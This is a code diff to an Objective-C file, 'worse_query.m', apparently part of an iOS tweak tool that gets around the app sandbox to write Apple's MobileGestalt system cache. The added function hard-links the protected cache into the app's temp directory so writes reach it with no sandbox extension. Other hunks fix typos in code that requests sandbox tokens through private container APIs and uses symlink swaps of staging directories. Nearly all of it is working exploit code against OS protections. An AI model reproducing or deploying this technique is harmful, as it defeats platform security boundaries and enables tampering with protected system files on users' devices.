@@ -1,5 +1,5 @@
 //
-// worse_query.m 
+// worse_query.m
 // Some API/return codes as forcequitOS/worse_query. GPL-3.0.
 //
 
@@ -51,9 +51,51 @@ static struct {
 } A;
 static BOOL loaded, loadFailed;
 static uint64_t FLAGS[3]; static int FLAGN;
+static int g_winner = -1;
+static BOOL g_dead = NO;
 
-static int g_winner = 1;
-static BOOL g_dead;
+// Hardlink route: no sandbox extension at all. link() only needs
+// file-read-metadata on the source and file-write-create on the new
+// directory, and the new path is the same inode, so a write through it
+// lands in MobileGestalt's cache.
+static NSString *g_hlPath;
+
+static NSString *wq_link_mg(NSString *target) {
+    struct stat st;
+    if (lstat(target.fileSystemRepresentation, &st) != 0) {
+        wq_log(@"hardlink: stat target errno=%d", errno);
+        return nil;
+    }
+    wq_log(@"hardlink: target mode=%o uid=%d nlink=%d", st.st_mode & 07777, st.st_uid, st.st_nlink);
+    if (access(target.fileSystemRepresentation, W_OK) != 0)
+        wq_log(@"hardlink: target not POSIX-writable errno=%d", errno);
+
+    NSString *dir = [NSTemporaryDirectory() stringByAppendingPathComponent:@"mg"];
+    [[NSFileManager defaultManager] createDirectoryAtPath:dir
+        withIntermediateDirectories:YES attributes:nil error:NULL];
+    NSString *lp = [dir stringByAppendingPathComponent:target.lastPathComponent];
+    unlink(lp.fileSystemRepresentation);
+    if (link(target.fileSystemRepresentation, lp.fileSystemRepresentation) != 0) {
+        wq_log(@"hardlink: link failed errno=%d", errno);
+        return nil;
+    }
+    struct stat ls;
+    if (lstat(lp.fileSystemRepresentation, &ls) != 0 || ls.st_ino != st.st_ino) {
+        wq_log(@"hardlink: inode mismatch");
+        return nil;
+    }
+    int fd = open(lp.fileSystemRepresentation, O_RDWR);
+    if (fd < 0) {
+        wq_log(@"hardlink: link not writable errno=%d, falling back", errno);
+        unlink(lp.fileSystemRepresentation);
+        return nil;
+    }
+    close(fd);
+    wq_log(@"hardlink: ok ino=%llu path=%@", (unsigned long long)ls.st_ino, lp);
+    return lp;
+}
+
+NSString *worse_query_hardlink_path(void) { return g_hlPath; }
 
 static BOOL wq_load(void) {
     if (loaded) return YES;
@@ -62,18 +104,18 @@ static BOOL wq_load(void) {
     if (!A.lib) { wq_log(@"LOAD dlopen: %s", dlerror()); loadFailed = YES; return NO; }
     A.create = (fn_create) dlsym(A.lib, "container_query_create");
     A.setclass = (fn_setclass) dlsym(A.lib, "container_query_set_class");
-    A.setids = (fn_setids) dysim(A.lib, "container_query_set_identifiers");
-    A.setgids = (fn_setids) dysim(A.lib, "container_query_set_group_identifiers");
-    A.setpart = (fn_setpart) dysim(A.lib, "container_query_operation_set_part");
-    A.setdom = (fn_setdom) dysim(A.lib, "container_query_operation_set_part_domain");
-    A.setflags = (fn_setflags) dysim(A.lib, "container_query_operation_set_flags");
-    A.result = (fn_result) dysim(A.lib, "container_query_get_single_result");
-    A.qfree = (fn_qfree) dysim(A.lib, "container_query_free");
-    A.token = (fn_token) dysim(A.lib, "container_copy_sandbox_token");
-    A.activate = (fn_activate) dysim(A.lib, "container_object_sandbox_extension_activate");
-    A.ofree = (fn_ofree) dysim(A.lib, "container_free_object");
-    A.consume = (fn_consume) dysim(RTLD_DEFAULT, "sandbox_extension_consume");
-    A.release = (fn_release) dysim(RTLD_DEFAULT, "sandbox_extension_release");
+    A.setids = (fn_setids) dlsym(A.lib, "container_query_set_identifiers");
+    A.setgids = (fn_setids) dlsym(A.lib, "container_query_set_group_identifiers");
+    A.setpart = (fn_setpart) dlsym(A.lib, "container_query_operation_set_part");
+    A.setdom = (fn_setdom) dlsym(A.lib, "container_query_operation_set_part_domain");
+    A.setflags = (fn_setflags) dlsym(A.lib, "container_query_operation_set_flags");
+    A.result = (fn_result) dlsym(A.lib, "container_query_get_single_result");
+    A.qfree = (fn_qfree) dlsym(A.lib, "container_query_free");
+    A.token = (fn_token) dlsym(A.lib, "container_copy_sandbox_token");
+    A.activate = (fn_activate) dlsym(A.lib, "container_object_sandbox_extension_activate");
+    A.ofree = (fn_ofree) dlsym(A.lib, "container_free_object");
+    A.consume = (fn_consume) dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+    A.release = (fn_release) dlsym(RTLD_DEFAULT, "sandbox_extension_release");
     if (!A.create || !A.setclass || !A.setids || !A.setgids || !A.setpart ||
         !A.setflags || !A.result || !A.qfree || !A.consume || (!A.token && !A.activate)) {
         wq_log(@"LOAD missing symbol (dom=%d act=%d)", A.setdom != NULL, A.activate != NULL);
@@ -93,9 +135,9 @@ static BOOL qw_openable(NSString *t, BOOL mustExist) {
     }
     if (S_ISDIR(st.st_mode)) { DIR *d = opendir(p); if (!d) return NO; closedir(d); return YES; }
     int fd = open(p, O_RDWR);
-    ]if (fd >= 0) { close(fd); return YES; }
+    if (fd >= 0) { close(fd); return YES; }
     fd = open(p, O_RDONLY);
-    if (fd >= 0) { close(fd); qw_log(@"PARTIAL read-only"); return YES; }
+    if (fd >= 0) { close(fd); wq_log(@"PARTIAL read-only"); return YES; }
     return NO;
 }
 
@@ -103,14 +145,13 @@ typedef struct { NSString *path; NSString *bak; BOOL moved, linked; } swap_t;
 
 static NSString *wq_unique(NSString *base) {
     NSFileManager *fm = [NSFileManager defaultManager];
-    if (![fm FileExistsAtPath:base]) return base;
+    if (![fm fileExistsAtPath:base]) return base;
     for (int i = 1; i < 100; i++) {
         NSString *c = [base stringByAppendingFormat:@"-%d", i];
         if (![fm fileExistsAtPath:c]) return c;
     }
     return base;
 }
-
 
 // Adopt a backup stranded by a crashed run, so the cache is never orphaned
 static void wq_adopt_leftover(NSString *path) {
@@ -141,7 +182,7 @@ static BOOL swap_begin(NSString *root, NSString *rel, NSString *target, swap_t *
     if (![fm fileExistsAtPath:parent])
             [fm createDirectoryAtPath:parent withIntermediateDirectories:YES attributes:nil error:nil];
 
-    wq_adopt_leftopver(p);
+    wq_adopt_leftover(p);
 
     struct stat st;
     if (lstat(p.fileSystemRepresentation, &st) == 0) {
@@ -214,7 +255,7 @@ static int64_t wq_query(uint64_t cls, xpc_object_t sid, BOOL asGroup, uint64_t p
     if (!obj) return -5;
 
     int64_t handle = -6;
-    if (activeFirst && A.activate) handle = A.activate(obj);
+    if (activateFirst && A.activate) handle = A.activate(obj);
     if (handle < 0 && A.token) {
         char *tok = A.token(obj);
         if (tok)  { handle = A.consume(tok); free(tok); }
@@ -240,8 +281,8 @@ static int64_t wq_run(const plan_t *p, NSString *target, NSString *group, NSStri
     xpc_object_t sid = nil; BOOL asGroup = YES;
     switch (p->ident) {
         case ID_GROUP: sid = xpc_string_create(group.UTF8String); break;
-        case ID_BUNDLE: sid = xpc_string_create(bundle.UTF8String); asGroup = NO; break; 
-        case ID_SG: sid = xpc_string_create("systembroup.com.apple.mobilegestaltcache"); break;
+        case ID_BUNDLE: sid = xpc_string_create(bundle.UTF8String); asGroup = NO; break;
+        case ID_SG: sid = xpc_string_create("systemgroup.com.apple.mobilegestaltcache"); break;
         case ID_GEOD: sid = xpc_string_create("com.apple.geod"); break;
         case ID_MULTI:
             sid = xpc_array_create(NULL, 0);
@@ -266,7 +307,7 @@ static int64_t wq_run(const plan_t *p, NSString *target, NSString *group, NSStri
     } else if (p->dom == DOM_STAGE) {
         stage = [[home stringByAppendingPathComponent:@"Library/Caches"]
                  stringByAppendingPathComponent:[NSString stringWithFormat:@".wqstage-%d", getpid()]];
-        NSFileManager *fm= [NSFileManager defaultManager];
+        NSFileManager *fm = [NSFileManager defaultManager];
         [fm createDirectoryAtPath:[stage stringByAppendingPathComponent:@"Library"]
             withIntermediateDirectories:YES attributes:nil error:nil];
         NSString *sc = [stage stringByAppendingPathComponent:@"Library/Caches"];
@@ -274,7 +315,7 @@ static int64_t wq_run(const plan_t *p, NSString *target, NSString *group, NSStri
         if (symlink(target.fileSystemRepresentation, sc.fileSystemRepresentation) != 0) {
             return -4;
         }
-        domS = [NSString stringWithFormat"@.wqstage-%d/Library/Caches", getpid()];
+        domS = [NSString stringWithFormat:@".wqstage-%d/Library/Caches", getpid()];
     }
 
     swap_t sw; memset(&sw, 0, sizeof(sw));
@@ -304,7 +345,7 @@ static int64_t wq_run(const plan_t *p, NSString *target, NSString *group, NSStri
 
     swap_end(&sw);
     if (stage) [[NSFileManager defaultManager] removeItemAtPath:stage error:nil];
-                                                                                                                                                                           return handle;
+    return handle;
 }
 
 static int64_t wq_attempt_rung(size_t i, NSString *target, NSString *group, NSString *bundle,
@@ -326,6 +367,12 @@ int64_t worse_query(NSString *target, NSString *group, bool alt_flags, bool crea
             struct stat st;
             if (lstat(target.fileSystemRepresentation, &st) != 0) { wq_log(@"missing"); return -255; }
         }
+
+        // Hardlink first. It needs no token, so it is immune to whatever the
+        // daemon refuses. On success the caller writes through the link path.
+        g_hlPath = wq_link_mg(target);
+        if (g_hlPath) { wq_log(@"HARDLINK route, no extension needed"); return 0; }
+
         if (!wq_load()) return -2;
 
         FLAGN = 0;
@@ -342,15 +389,13 @@ int64_t worse_query(NSString *target, NSString *group, bool alt_flags, bool crea
             handle = wq_attempt_rung((size_t)g_winner, target, group, bundle, home, mustExist);
             if (handle >= 0) { wq_log(@"SUCCESS winner %d", g_winner); return handle; }
         }
-        if (!g_dead || handle < 0) {
-            for (size_t i = 0; i < RUNG_N && handle < 0; i++) {
-                if (g_winner >= 0 && (int)i == g_winner) continue;
-                handle = wq_attempt_rung(i, target, group, bundle, home, mustExist);
-                if (handle >= 0) { g_winner = (int)i; g_dead = NO; break; }
-            }
+        for (size_t i = 0; i < RUNG_N && handle < 0; i++) {
+            if (g_winner >= 0 && (int)i == g_winner) continue;
+            handle = wq_attempt_rung(i, target, group, bundle, home, mustExist);
+            if (handle >= 0) { g_winner = (int)i; g_dead = NO; break; }
         }
 
-        if (handle < 0 && bundle.length && !g_dead) {
+        if (handle < 0 && bundle.length) {
             NSFileManager *fm = [NSFileManager defaultManager];
             NSString *lib = [home stringByAppendingPathComponent:@"Library"];
             NSString *bak = wq_unique([lib stringByAppendingFormat:@".wq-%d", getpid()]);
@@ -381,7 +426,7 @@ int64_t worse_query(NSString *target, NSString *group, bool alt_flags, bool crea
 }
 
 void worse_query_release(int64_t handle) {
-    if (handle < 0) return;
+    if (handle <= 0) return;
     if (!A.release) A.release = (fn_release)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
     if (A.release) A.release(handle);
 }
